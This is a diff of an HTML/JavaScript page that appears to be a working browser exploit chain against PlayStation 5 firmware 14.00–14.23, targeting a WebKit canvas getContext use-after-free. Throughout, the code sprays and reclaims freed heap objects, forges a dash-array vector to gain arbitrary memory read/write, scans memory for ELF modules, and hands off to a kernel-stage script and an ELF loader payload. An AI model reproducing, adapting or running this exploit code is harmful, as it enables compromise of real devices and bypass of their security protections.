@@ -94,7 +94,7 @@
     <span class="pill" id="st">boot</span>
     <span class="pill mono" id="fwpill">fw ?</span>
   </div>
-  <div class="sub mono">CVE-2026-43720 · getContext reentrant UAF · <span id="ver">v2.0.1</span></div>
+  <div class="sub mono">CVE-2026-43720 · getContext reentrant UAF · <span id="ver">v2.1.0</span></div>
 </header>
 
 <div class="banner" id="banner"></div>
@@ -109,11 +109,11 @@
         <li data-st="idle">reclaim slot<span class="dot"></span></li>
         <li data-st="idle">confirm alias<span class="dot"></span></li>
         <li data-st="idle">grow state stack<span class="dot"></span></li>
-        <li data-st="idle">free + reclaim<span class="dot"></span></li>
-        <li data-st="idle">leak pointers<span class="dot"></span></li>
-        <li data-st="idle">forge vector<span class="dot"></span></li>
+        <li data-st="idle">free + reclaim ctx<span class="dot"></span></li>
+        <li data-st="idle">probe base<span class="dot"></span></li>
+        <li data-st="idle">locate module<span class="dot"></span></li>
         <li data-st="idle">arb read/write<span class="dot"></span></li>
-        <li data-st="idle">kernel stage<span class="dot"></span></li>
+        <li data-st="idle">surface scan<span class="dot"></span></li>
       </ol>
     </div>
   </div>
@@ -127,6 +127,7 @@
         <dt>attempt</dt><dd id="att">—</dd>
         <dt>alias</dt><dd id="alias">—</dd>
         <dt>AB mode</dt><dd id="mode">—</dd>
+        <dt>base</dt><dd id="base">—</dd>
       </dl>
     </div>
   </div>
@@ -151,9 +152,9 @@
   <div class="card">
     <div class="h"><span>Notes</span></div>
     <div class="b"><p class="note">
-      Tethered — re-run after reboot. One trigger per document; failures reload automatically (6 max).
-      Forge offsets are unverified on 14.2x: the classify stage decides whether the ArrayBuffer landed on
-      the context or its state buffer and picks the target accordingly.
+      Tethered — re-run after reboot. One trigger per document; stages 3 and 5 reload on failure (6 max).
+      Stage 6 needs a base address: use <span class="mono">Next base</span> to walk the heap one page per
+      reload. An unmapped page kills the tab rather than throwing, so surviving to stage 7 is the hit signal.
     </p></div>
   </div>
 
@@ -161,6 +162,7 @@
 
 <footer>
   <button id="go">Run</button>
+  <button class="alt" id="next">Next base</button>
   <button class="alt" id="copy">Copy URL</button>
   <button class="alt" id="harness">Harness</button>
 </footer>
@@ -168,7 +170,7 @@
 <script>
 "use strict";
 
-/* ── storage (may be blocked in sandboxed / partitioned contexts) ────── */
+/* ── storage (blocked in sandboxed / partitioned contexts) ───────────── */
 const Store = (() => {
   const mem = Object.create(null);
   let live = false;
@@ -215,9 +217,6 @@ const bump = i => { STEPI = i; step(i, 'run'); };
 log('script alive', 'dim');
 
 /* ── firmware table ─────────────────────────────────────────────────── */
-/* WK block is shared: 14.00–14.23 all ship the WebKit_1400 source group,
-   so CanvasRenderingContext2D / State layouts are common.
-   SYMBOLS + KRW are per-firmware and must be derived on 14.2x. */
 const FWDB = {
   '14.00': { known: false }, '14.02': { known: false },
   '14.10': { known: false }, '14.20': { known: false },
@@ -227,23 +226,23 @@ const FWDB = {
 
 /* CanvasRenderingContext2D (768B) — Sony WK-1400, IsoHeap off */
 const WK = {
-  ctx_canvas: 32,   // Ref<HTMLCanvasElement>, GC reads it
-  ctx_stack:  112,  // Vector<State>: buffer | capacity(u32) | size(u32)
-  ctx_inline: 128,  // inline State buffer
-  ctx_saves:  592,  // m_unrealizedSaveCount
-  st_lw:      48,   // lineWidth   double
+  ctx_canvas: 32,
+  ctx_stack:  112,
+  ctx_inline: 128,
+  ctx_saves:  592,
+  st_lw:      48,
   st_mitre:   56,
   st_alpha:   64,
-  st_dash:    168,  // Vector<double> — the primitive
+  st_dash:    168,
   st_size:    376
 };
 
 const SYS = { mmap: 477, munmap: 73, jitshm_create: 533, jitshm_alias: 534, pipe2: 539 };
-const CAP = 11;                    // capacity after 8x save()
-const CLASS = CAP * WK.st_size;    // 4136 -> bmalloc 4608
+const CAP = 11;
+const CLASS = CAP * WK.st_size;
 
 /* ── state ──────────────────────────────────────────────────────────── */
-const S = { dang: null, live: null, sb: [], ctx: [], sbAB: null, ctxAB: null, mode: null, leak: [] };
+const S = { dang: null, live: null, sp: [], ctx: [], ctxAB: null, mode: null, leak: [] };
 
 /* ── gate ───────────────────────────────────────────────────────────── */
 const QS = new URLSearchParams(location.search);
@@ -251,6 +250,7 @@ const UA = navigator.userAgent;
 const UA_MATCH = /PlayStation\s*5[\/\s]+([\d.]+)/i.exec(UA);
 const FW = QS.get('fw') || (UA_MATCH && UA_MATCH[1]) || '';
 const ATT = +(Store.get('ul.att') || 0);
+const LASTBASE = Store.get('ul.base') || '';
 
 setField('ua', UA.length > 96 ? UA.slice(0, 96) + '…' : UA);
 setField('fw', FW || 'unknown');
@@ -264,14 +264,12 @@ else setSt('ready');
 
 if (!Store.live) {
   $('banner').className = 'banner on';
-  $('banner').textContent = 'Storage blocked — auto-retry counter is in memory only and resets on reload.';
+  $('banner').textContent = 'Storage blocked — retry counter and base walk are in memory only and reset on reload.';
 }
 
 $('copy').onclick = () => {
   const u = location.origin + location.pathname + '?fw=' + (FW || '14.23');
-  if (navigator.clipboard && navigator.clipboard.writeText) {
-    navigator.clipboard.writeText(u).catch(() => {});
-  }
+  if (navigator.clipboard && navigator.clipboard.writeText) navigator.clipboard.writeText(u).catch(() => {});
   log(u, 'dim');
 };
 
@@ -281,9 +279,12 @@ $('harness').onclick = () => {
   if (p.classList.contains('on')) location.hash = 'panel';
 };
 
-/* ── 1. primitive ───────────────────────────────────────────────────── */
-/* outer MUST be bitmaprenderer (80B, different class from 2d's 768B),
-   inner MUST be 2d, getter MUST come from defineProperty (not Proxy). */
+$('next').onclick = () => {
+  const cur = BigInt(Store.get('ul.base') || '0x8000000000');
+  location.search = '?fw=' + encodeURIComponent(FW || '14.22') + '&base=0x' + (cur + 0x1000n).toString(16);
+};
+
+/* ── 1. primitive (unchanged) ───────────────────────────────────────── */
 const Prim = (() => {
   const SPRAY = 500, SENT = 7.25;
 
@@ -325,26 +326,26 @@ const Prim = (() => {
 /* ── 2. grow / free / reclaim / forge ───────────────────────────────── */
 const RW = (() => {
   const view = (ab, C) => new C(ab);
-  let bits = null;   // BigUint64Array over the ctx AB
+  let bits = null;
 
   const bind = p => { S.dang = p.dangling; S.live = p.live; };
 
   /* push m_stateStack out-of-line: 8 saves -> capacity 11, class 4608 */
   const grow = () => {
     for (let i = 0; i < 8; i++) S.dang.save();
-    const rc = S.dang.m_unrealizedSaveCount;
-    return typeof rc === 'number' ? rc : CAP;
+    return 8;
   };
 
-  /* free: resize resets the stack (drops the OOL buffer), second trigger
-     frees a fresh 768B slot so the AB(768) spray has something to take. */
-  const free = () => {
-    try { S.live.canvas.width = 1; } catch (_) {}
-    const c = document.createElement('canvas');
-    c.width = 1; c.height = 1;
-    try {
-      c.getContext('bitmaprenderer', { get alpha() { c.getContext('2d'); return true; } });
-    } catch (_) {}
+  /* a real size change resets canvas + context state and drops the OOL
+     stack; then drop the live wrapper and force GC so the ctx itself dies */
+  const free = async () => {
+    try { S.dang.canvas.width = 2; } catch (_) {}
+    for (let i = 0; i < S.sp.length; i++) if (S.sp[i] === S.live) S.sp[i] = null;
+    S.live = null;
+    let junk = new Array(4000);
+    for (let i = 0; i < 4000; i++) junk[i] = new Float64Array(256);
+    junk = null;
+    await new Promise(r => setTimeout(r, 150));
   };
 
   const spray = (n, bytes) => {
@@ -353,17 +354,18 @@ const RW = (() => {
     return a;
   };
 
-  /* stale State structs still hold live WebCore pointers at +224 (FontProxy
-     vptr) and in the transform tail. Read them straight out of the AB. */
-  const scanLeak = () => {
-    const out = [];
-    const q = view(S.sbAB, BigUint64Array);
-    const lim = Math.min(q.length, CLASS / 8);
-    for (let i = 0; i < lim; i++) {
-      const v = q[i];
-      if (v >= 0x8000000000n && v < 0x80000000000n && (v & 0x7n) === 0n) out.push({ i, v });
+  /* context ABs only. A stale header still points at the freed state buffer
+     and yields 8 items; our zeroed header yields 0. That is the discriminator. */
+  const reclaim = async () => {
+    S.ctx = spray(600, 768);
+    for (let i = 0; i < S.ctx.length; i++) {
+      const q = view(S.ctx[i], BigUint64Array);
+      q[WK.ctx_stack / 8] = 0n;
+      try {
+        if (S.dang.getLineDash().length === 0) { S.ctxAB = S.ctx[i]; bits = q; S.mode = 'ctx'; return 'ctx'; }
+      } catch (_) {}
     }
-    return out;
+    return 'none';
   };
 
   const forge = (addr, cap, size) => {
@@ -380,7 +382,7 @@ const RW = (() => {
      on the intermediate values (DAZ). */
   const rd = (addr, n) => {
     forge(addr, n, n);
-    const g = S.live.getLineDash();
+    const g = S.dang.getLineDash();
     const f = new Float64Array(n);
     const c = Math.min(n, g.length);
     for (let i = 0; i < c; i++) f[i] = g[i];
@@ -391,78 +393,45 @@ const RW = (() => {
     forge(addr, vals.length, vals.length);
     const a = new Array(vals.length);
     for (let i = 0; i < vals.length; i++) a[i] = Number(vals[i]);
-    S.live.setLineDash(a);
+    S.dang.setLineDash(a);
   };
 
   const w1 = (addr, v) => wr(addr, [v]);
   const r1 = addr => rd(addr, 1)[0];
 
-  /* classify which AB we actually landed on */
-  const reclaim = () => {
-    S.sb = spray(400, CLASS);
-    S.ctx = spray(400, 768);
-
-    for (let i = 0; i < S.sb.length; i++) {
-      const f = new Float64Array(S.sb[i]);
-      f[WK.st_lw / 8] = 1.5;
-      if (S.dang.lineWidth === 1.5) { S.sbAB = S.sb[i]; break; }
+  /* forward scan from a known-mapped page for ELF headers */
+  const scanElf = (from, span) => {
+    const hits = [];
+    const lim = from + BigInt(span);
+    for (let p = from; p < lim; p += 0x1000n) {
+      let h;
+      try { h = rd(p, 1); } catch (_) { break; }
+      if ((h[0] & 0xffffffffn) === 0x464c457fn) hits.push(p);
     }
-    if (!S.sbAB) return 'none';
-
-    S.leak = scanLeak();
-    if (!S.leak.length) return 'no-leak';
-
-    /* probe each 768 AB for the ctx hypothesis: header -> leaked ptr */
-    const probe = S.leak[0].v;
-    for (let i = 0; i < S.ctx.length; i++) {
-      const q = view(S.ctx[i], BigUint64Array);
-      const u = view(S.ctx[i], Uint32Array);
-      q[WK.ctx_stack / 8] = probe;
-      u[WK.ctx_stack / 4 + 2] = 4;
-      u[WK.ctx_stack / 4 + 3] = 4;
-      try {
-        const g = S.dang.getLineDash();
-        if (g && g.length) { S.ctxAB = S.ctx[i]; bits = q; S.mode = 'ctx'; return 'ctx'; }
-      } catch (_) {}
-    }
-
-    S.mode = 'statebuf';
-    return 'statebuf';
+    return hits;
   };
 
-  const selftest = () => {
-    if (S.mode !== 'ctx') return false;
-    return rd(S.leak[0].v, 2).length === 2;
-  };
-
-  return { bind, grow, free, reclaim, forge, rd, wr, w1, r1, selftest, get mode() { return S.mode; } };
+  return { bind, grow, free, reclaim, forge, rd, wr, w1, r1, scanElf, get mode() { return S.mode; } };
 })();
 
-/* ── 3. symbol resolution (stub — port runtime-derive here) ─────────── */
-const Sym = (() => {
-  const resolve = base => {
-    log('sym: libkernel @ 0x' + base.toString(16), 'hi');
-    log('sym: dynsym walk not wired — needs runtime-derive port', 'warn');
-    return { libkernel: base, libc: 0n };
-  };
-  return { resolve };
-})();
-
-/* ── 4. kernel stage ────────────────────────────────────────────────── */
- const Kernel = (() => {
+/* ── 3. kernel stage (finder bridge) ────────────────────────────────── */
+const Kernel = (() => {
   const tryExploit = async () => {
-    if (!window.__F) { log('finder: stage9 not loaded', 'bad'); return false; }
+    if (!window.__F) { log('finder: stage9.js not loaded', 'bad'); return false; }
     const read = async (a, n) => {
       const out = new Uint8Array(n);
       for (let o = 0; o < n; o += 256) {
         const len = Math.min(256, n - o);
-        const blk = window.__RW.rd(BigInt(a) + BigInt(o), len);
+        const blk = RW.rd(BigInt(a) + BigInt(o), len);
         out.set(new Uint8Array(blk.buffer, 0, len), o);
       }
       return out;
     };
     try {
-      const r = await window.__F.scan(read, window.__S.leak.map(e => e.v), log);
+      const cands = S.leak.length
+        ? S.leak.map(e => ({ v: e.v }))
+        : S.leak;
+      const r = await window.__F.scan(read, cands, log);
       log('finder: ' + r.summary.verdict, r.summary.tier1 ? 'ok' : 'warn');
       const blob = new Blob([JSON.stringify(window.__F.report(r), null, 2)], { type: 'application/json' });
       const a = document.createElement('a');
@@ -475,7 +444,7 @@ const Sym = (() => {
   return { tryExploit };
 })();
 
-/* ── 5. payload load (script tag: survives https->http) ─────────────── */
+/* ── 4. payload load ────────────────────────────────────────────────── */
 const Load = (() => {
   const elfldr = async () => {
     log('load: elfldr…', 'dim');
@@ -491,13 +460,13 @@ const Load = (() => {
   return { elfldr };
 })();
 
-/* ── 6. orchestration ───────────────────────────────────────────────── */
+/* ── 5. orchestration ───────────────────────────────────────────────── */
 const Chain = (() => {
   const run = async () => {
     if (!UA_MATCH && !QS.get('fw')) die('not a PS5 user agent — append ?fw=14.22');
     if (!FWDB[FW]) die('fw ' + FW + ' outside 14.00–14.23');
     if (ATT >= 6) die('6 attempts exhausted — close the tab');
-    if (!FWDB[FW].known) log('fw ' + FW + ': offsets undrived, leak-only', 'warn');
+    if (!FWDB[FW].known) log('fw ' + FW + ': offsets undrived', 'warn');
 
     setSt('running');
     log('attempt ' + (ATT + 1) + ' on fw ' + FW);
@@ -508,14 +477,14 @@ const Chain = (() => {
     const p = Prim.confirm(d, sp);
     if (!p) {
       Store.set('ul.att', String(ATT + 1));
-      step(2, 'bad');
-      setSt('reload', 'warn');
-      log('reloading in 1.5s…', 'warn');
+      step(2, 'bad'); setSt('reload', 'warn');
+      log('no alias — reloading', 'warn');
       setTimeout(() => location.reload(), 1500);
       return;
     }
     step(2, 'ok');
     Store.set('ul.att', '0');
+    S.sp = sp;
     setField('alias', 'spray[' + p.idx + ']');
     log('alias confirmed at spray[' + p.idx + ']', 'ok');
     RW.bind(p);
@@ -523,48 +492,64 @@ const Chain = (() => {
     bump(3);
     const rc = RW.grow();
     step(3, 'ok');
-    log('stack grown, saveCount ' + rc + ' (target ' + CAP + ')');
+    log('stack grown, ' + rc + ' saves, saveCount ' + S.dang.m_unrealizedSaveCount);
 
     bump(4);
-    RW.free();
-    const mode = RW.reclaim();
-    if (mode === 'none') { step(4, 'bad'); die('reclaim failed — no AB in hole'); }
-    if (mode === 'no-leak') { step(4, 'bad'); die('reclaimed but no stale pointers'); }
+    await RW.free();
+    const mode = await RW.reclaim();
+    if (mode === 'none') {
+      Store.set('ul.att', String(ATT + 1));
+      step(4, 'bad'); setSt('reload', 'warn');
+      log('no ctx AB in hole — reloading', 'warn');
+      setTimeout(() => location.reload(), 1500);
+      return;
+    }
     step(4, 'ok');
     setField('mode', mode);
-    log('reclaimed, mode=' + mode, 'ok');
+    log('ctx reclaimed, header zeroed', 'ok');
 
     bump(5);
-    if (!RW.selftest()) log('selftest soft-fail, continuing', 'warn');
-    else step(5, 'ok');
-    log('leak: ' + S.leak.length + ' candidates, first 0x' + S.leak[0].v.toString(16), 'ok');
+    const BASE = QS.get('base') ? BigInt(QS.get('base')) : null;
+    if (!BASE) {
+      step(5, 'bad'); setSt('need base', 'warn');
+      log('no base — press Next base to start the walk', 'warn');
+      return;
+    }
+    Store.set('ul.base', BASE.toString());
+    setField('base', '0x' + BASE.toString(16));
+    log('probe 0x' + BASE.toString(16), 'hi');
+    RW.forge(BASE, 1, 1);
+    const g = S.dang.getLineDash();
+    step(5, 'ok');
+    log('page mapped — len ' + g.length + ' v ' + g[0], 'ok');
 
     bump(6);
-    try {
-      const b = RW.r1(S.leak[0].v);
-      step(6, 'ok');
-      log('forge ok, read-back 0x' + b.toString(16), 'ok');
-    } catch (e) {
-      step(6, 'bad');
-      die('forge read faulted — page will reload');
+    const hits = RW.scanElf(BASE, 0x200000);
+    if (!hits.length) {
+      step(6, 'bad'); setSt('no module', 'warn');
+      log('no ELF in 2MB window — try Next base', 'warn');
+      return;
     }
+    step(6, 'ok');
+    S.leak = hits.map(v => ({ v }));
+    log('modules: ' + hits.map(h => '0x' + h.toString(16)).join(' '), 'ok');
 
     bump(7);
+    const b0 = RW.r1(hits[0]);
     step(7, 'ok');
-    log('arb R/W live', 'ok');
+    log('arb R/W live, magic 0x' + b0.toString(16), 'ok');
 
     bump(8);
-    const lk = Sym.resolve(S.leak[0].v);
-    const k = await Kernel.tryExploit(lk);
-    if (k) await Load.elfldr();
-    step(8, k ? 'ok' : 'bad');
-    setSt(k ? 'kernel ok' : 'userland only', k ? 'ok' : 'warn');
+    const ok = await Kernel.tryExploit();
+    step(8, ok ? 'ok' : 'bad');
+    setSt(ok ? 'scan ok' : 'scan fail', ok ? 'ok' : 'warn');
+    if (ok) await Load.elfldr().catch(() => {});
     log('done', 'ok');
   };
   return { run };
 })();
 
-/* ── 7. harness ─────────────────────────────────────────────────────── */
+/* ── 6. harness ─────────────────────────────────────────────────────── */
 (() => {
   const hl = $('hlog');
   const say = (msg, cls) => {
@@ -585,13 +570,12 @@ const Chain = (() => {
         const p = Prim.confirm(d, sp);
         if (!p) code = 'no-alias';
         else {
+          S.sp = sp;
           RW.bind(p);
           RW.grow();
-          RW.free();
-          const mode = RW.reclaim();
-          if (mode === 'none') code = 'no-reclaim';
-          else if (mode === 'no-leak') code = 'no-leak';
-          else if (mode !== 'ctx') code = 'sb-only';
+          await RW.free();
+          const mode = await RW.reclaim();
+          if (mode === 'none') code = 'no-ctx';
         }
       } catch (_) { code = 'throw'; }
       codes.push(code);
@@ -603,9 +587,9 @@ const Chain = (() => {
 
   $('hrep').onclick = () => {
     const blob = new Blob([JSON.stringify({
-      ua: UA, fw: FW, att: ATT, mode: S.mode, version: $('ver').textContent,
-      leakCount: S.leak.length, leak: S.leak.slice(0, 64).map(e => e.v.toString(16)),
-      at: Date.now()
+      ua: UA, fw: FW, att: ATT, mode: S.mode, base: QS.get('base'),
+      version: $('ver').textContent, leakCount: S.leak.length,
+      leak: S.leak.slice(0, 64).map(e => e.v.toString(16)), at: Date.now()
     }, null, 2)], { type: 'application/json' });
     const a = document.createElement('a');
     a.href = URL.createObjectURL(blob);
@@ -613,7 +597,7 @@ const Chain = (() => {
     a.click();
   };
 })();
-  
+
 /* ── boot ───────────────────────────────────────────────────────────── */
 $('go').onclick = async () => {
   const b = $('go');
@@ -627,11 +611,12 @@ if (ATT > 0) {
   log('resuming attempt ' + (ATT + 1) + ' after reload', 'warn');
   $('go').click();
 }
+if (LASTBASE) log('last base 0x' + BigInt(LASTBASE).toString(16) + ' — Next base continues', 'dim');
 if (QS.get('harness')) $('harness').click();
 
 log('ready — fw ' + (FW || '?'), 'dim');
 </script>
-  <script>window.__RW = RW; window.__S = S;</script>
+<script>window.__RW = RW; window.__S = S;</script>
 <script type="module" src="./stage9.js"></script>
 </body>
 </html>
